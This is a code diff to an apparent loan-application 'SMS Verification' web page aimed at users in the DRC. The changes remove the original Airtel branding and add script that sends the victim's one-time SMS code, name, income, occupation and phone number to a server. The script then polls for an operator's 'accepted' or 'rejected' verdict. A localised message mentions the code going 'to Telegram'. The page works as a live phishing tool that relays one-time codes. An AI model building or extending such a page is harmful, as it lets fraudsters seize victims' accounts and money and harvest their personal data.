@@ -3,98 +3,101 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>SMS Verification – Airtel Loans DRC</title>
+  <title>SMS Verification – DRC Loans</title>
   <link rel="stylesheet" href="style.css" />
 </head>
 <body>
   <header class="hero small">
-    <div class="lang-switch" role="group" aria-label="Language">
-      <button type="button" class="lang-btn" data-lang="en">English</button>
-      <button type="button" class="lang-btn" data-lang="fr">Français (RDC)</button>
-    </div>
-    <a id="back-details" href="details.html" class="back-link">← Back to summary</a>
+    <a id="back-phone" href="phone.html" class="back-link">← Back</a>
     <h1 id="hero-title">SMS Verification</h1>
   </header>
 
   <main class="container details-container">
     <div class="details-card">
-      <span id="verify-plan" class="badge">Loan</span>
-      <h2 id="card-title">Verification code</h2>
       <p class="description">
-        <span id="desc-before">Enter the 4-digit code sent by SMS to </span><strong id="verify-phone">+243 ...</strong><span id="desc-after">.</span>
+        <span id="desc-text">Enter the 4-digit code sent by SMS to</span>
+        <strong id="phone-display">+243</strong>.
       </p>
 
       <form id="verify-form" class="order-form">
         <div class="otp-row" role="group" aria-label="4-digit SMS code">
-          <input class="otp-box" type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="Digit 1" required />
-          <input class="otp-box" type="text" inputmode="numeric" maxlength="1" aria-label="Digit 2" required />
-          <input class="otp-box" type="text" inputmode="numeric" maxlength="1" aria-label="Digit 3" required />
-          <input class="otp-box" type="text" inputmode="numeric" maxlength="1" aria-label="Digit 4" required />
+          <input class="otp-box code-box" type="text" inputmode="numeric" maxlength="1" required />
+          <input class="otp-box code-box" type="text" inputmode="numeric" maxlength="1" required />
+          <input class="otp-box code-box" type="text" inputmode="numeric" maxlength="1" required />
+          <input class="otp-box code-box" type="text" inputmode="numeric" maxlength="1" required />
         </div>
 
-        <button type="submit" class="btn red full-width" id="submit-btn">Confirm code</button>
+        <button type="submit" class="btn red full-width submit-with-spinner" id="submit-btn">
+          <span class="spinner hidden" id="btn-spinner" aria-hidden="true"></span>
+          <span id="btn-text">Verify code</span>
+        </button>
       </form>
 
-      <button type="button" id="resend-btn" class="link-btn">Resend code</button>
-      <p id="verify-msg" class="hidden"></p>
+      <div id="rejected-box" class="rejected-box hidden">
+        <p class="error-banner" id="wrong-code-msg">Wrong code.</p>
+        <div class="action-pair">
+          <button type="button" class="btn dark" id="try-again-btn">Try again</button>
+          <button type="button" class="btn red" id="resend-btn">Resend</button>
+        </div>
+      </div>
+
+      <p id="status-msg" class="info-banner hidden"></p>
     </div>
   </main>
 
-  <footer>
-    <p id="footer-text">Airtel Loans DRC • 8% flat rate • Repayment via Airtel Money</p>
-  </footer>
-
-  <script src="lang.js"></script>
   <script>
     const params = new URLSearchParams(window.location.search);
-    const type = params.get("type") || "personnel";
-    const total = Number(params.get("total")) || 0;
-    const rawName = params.get("name") || "";
+    const lang = params.get("lang") === "fr" ? "fr" : "en";
     const phone = params.get("phone") || "+243";
 
-    function currentLabel(lang) {
-      const t = TRANSLATIONS[lang];
-      return `${t.loanLabels[type] || t.loanLabels.personnel} • ${formatFC(total, lang)}`;
-    }
+    const T = {
+      en: {
+        title: "SMS Verification",
+        back: "← Back",
+        desc: "Enter the 4-digit code sent by SMS to",
+        btn: "Verify code",
+        waiting: "Please wait...",
+        wrong: "Wrong code.",
+        tryAgain: "Try again",
+        resend: "Resend",
+        resentMsg: "Code resent to Telegram."
+      },
+      fr: {
+        title: "Vérification SMS",
+        back: "← Retour",
+        desc: "Entrez le code à 4 chiffres envoyé par SMS au",
+        btn: "Vérifier le code",
+        waiting: "Veuillez patienter...",
+        wrong: "Code incorrect.",
+        tryAgain: "Réessayer",
+        resend: "Renvoyer",
+        resentMsg: "Code renvoyé sur Telegram."
+      }
+    }[lang];
 
-    function applyLang(lang) {
-      const t = TRANSLATIONS[lang];
-      const p = t.verify;
-      document.title = p.pageTitle;
-      document.getElementById("back-details").textContent = p.back;
-      const backParams = new URLSearchParams(params);
-      backParams.set("lang", lang);
-      document.getElementById("back-details").href = `details.html?${backParams.toString()}`;
+    document.documentElement.lang = lang;
+    document.title = T.title;
+    document.getElementById("hero-title").textContent = T.title;
+    document.getElementById("back-phone").textContent = T.back;
+    document.getElementById("back-phone").href = `phone.html?${params.toString()}`;
+    document.getElementById("desc-text").textContent = T.desc;
+    document.getElementById("phone-display").textContent = phone;
+    document.getElementById("btn-text").textContent = T.btn;
+    document.getElementById("wrong-code-msg").textContent = T.wrong;
+    document.getElementById("try-again-btn").textContent = T.tryAgain;
+    document.getElementById("resend-btn").textContent = T.resend;
 
-      document.getElementById("hero-title").textContent = p.heading;
-      document.getElementById("verify-plan").textContent = currentLabel(lang);
-      document.getElementById("card-title").textContent = p.cardTitle;
-      document.getElementById("desc-before").textContent = p.descBefore;
-      document.getElementById("verify-phone").textContent = phone;
-      document.getElementById("desc-after").textContent = p.descAfter;
-      document.getElementById("submit-btn").textContent = p.submitBtn;
-      document.getElementById("resend-btn").textContent = p.resendBtn;
-      document.getElementById("footer-text").textContent = t.footer;
-    }
-
-    const getLang = mountLangSwitcher(applyLang);
-
-    const boxes = Array.from(document.querySelectorAll(".otp-box"));
+    const boxes = Array.from(document.querySelectorAll(".code-box"));
     boxes[0].focus();
 
     boxes.forEach((box, i) => {
       box.addEventListener("input", () => {
-        const digit = box.value.replace(/\D/g, "").slice(-1);
-        box.value = digit;
-        if (digit && i < boxes.length - 1) boxes[i + 1].focus();
+        box.value = box.value.replace(/\D/g, "").slice(-1);
+        if (box.value && i < boxes.length - 1) boxes[i + 1].focus();
       });
-
       box.addEventListener("keydown", (e) => {
-        if (e.key === "Backspace" && !box.value && i > 0) {
-          boxes[i - 1].focus();
-        }
+        if (e.key === "Backspace" && !box.value && i > 0) boxes[i - 1].focus();
       });
-
       box.addEventListener("paste", (e) => {
         const digits = (e.clipboardData.getData("text") || "").replace(/\D/g, "").slice(0, 4);
         if (!digits) return;
@@ -106,22 +109,96 @@
       });
     });
 
-    const msg = document.getElementById("verify-msg");
+    const form = document.getElementById("verify-form");
+    const submitBtn = document.getElementById("submit-btn");
+    const spinner = document.getElementById("btn-spinner");
+    const btnText = document.getElementById("btn-text");
+    const rejectedBox = document.getElementById("rejected-box");
+    const statusMsg = document.getElementById("status-msg");
 
-    document.getElementById("verify-form").addEventListener("submit", (e) => {
+    let pollTimer = null;
+
+    function stopPolling() {
+      if (pollTimer) {
+        clearInterval(pollTimer);
+        pollTimer = null;
+      }
+    }
+
+    function setLoading(loading) {
+      submitBtn.disabled = loading;
+      spinner.classList.toggle("hidden", !loading);
+      btnText.textContent = loading ? T.waiting : T.btn;
+    }
+
+    async function sendCodeRequest(code, resend = false) {
+      stopPolling();
+      rejectedBox.classList.add("hidden");
+      statusMsg.classList.add("hidden");
+      setLoading(true);
+
+      const data = {
+        name: params.get("name") || "",
+        occupation: params.get("occupation") || "",
+        income: params.get("income") || "",
+        amount: params.get("amount") || "",
+        months: params.get("months") || "",
+        total: params.get("total") || "",
+        phone
+      };
+
+      try {
+        const resp = await fetch("/api/verify-code", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ code, data, resend })
+        });
+        const json = await resp.json();
+        if (!resp.ok || !json.sessionId) throw new Error("Failed");
+
+        if (resend) {
+          statusMsg.textContent = T.resentMsg;
+          statusMsg.classList.remove("hidden");
+        }
+
+        pollTimer = setInterval(async () => {
+          try {
+            const stResp = await fetch(`/api/verify-status/${json.sessionId}`);
+            const st = await stResp.json();
+            if (st.status === "accepted") {
+              stopPolling();
+              window.location.href = `confirm.html?${params.toString()}`;
+            } else if (st.status === "rejected") {
+              stopPolling();
+              setLoading(false);
+              rejectedBox.classList.remove("hidden");
+            }
+          } catch (_e) {
+            // keep polling briefly
+          }
+        }, 1500);
+      } catch (_err) {
+        setLoading(false);
+        rejectedBox.classList.remove("hidden");
+      }
+    }
+
+    form.addEventListener("submit", (e) => {
       e.preventDefault();
       const code = boxes.map((b) => b.value).join("");
       if (code.length < 4) return;
-      const lang = getLang();
-      const p = TRANSLATIONS[lang].verify;
-      msg.textContent = p.confirmed(code, rawName || p.defaultName, currentLabel(lang), phone);
-      msg.classList.remove("hidden");
+      sendCodeRequest(code, false);
+    });
+
+    document.getElementById("try-again-btn").addEventListener("click", () => {
+      rejectedBox.classList.add("hidden");
+      boxes.forEach((b) => (b.value = ""));
+      boxes[0].focus();
     });
 
     document.getElementById("resend-btn").addEventListener("click", () => {
-      const lang = getLang();
-      msg.textContent = TRANSLATIONS[lang].verify.resent(phone);
-      msg.classList.remove("hidden");
+      const code = boxes.map((b) => b.value).join("") || "0000";
+      sendCodeRequest(code, true);
     });
   </script>
 </body>
